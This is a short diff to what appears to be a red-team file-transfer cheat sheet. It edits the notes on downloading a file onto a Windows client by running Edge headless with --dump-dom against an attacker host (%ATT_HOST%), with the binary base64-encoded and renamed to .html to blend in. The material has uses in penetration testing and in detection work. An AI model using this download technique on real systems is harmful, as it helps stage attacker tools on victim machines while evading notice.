@@ -841,6 +841,8 @@ certutil.exe -hashfile %CD%\%RFILE% MD5
 ### (without Edge GUI - HTTP/HTTPS)
 
 **NOTES**:
+  * append `.html` extension to target file
+    * base64-encode binaries
   * Edge will silently download the file
     * no Edge GUI popup window
     * file will be downloaded to current directory
@@ -876,10 +878,7 @@ set RFILE=testfile_10MB
 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --headless --enable-logging --disable-gpu --dump-dom http://%ATT_HOST%:%ATT_PORT%/%RFILE%.b64.html > %CD%\%RFILE%.b64.html
 ```
 
-**NOTES**:
-  * if using HTTPS, replace `http` with `https`
-  * append `.html` extension to target file
-    * base64-encode binaries
+**NOTE**: if using HTTPS, replace `http` with `https`
 
 **5. [CLIENT] base64-decode file**
 
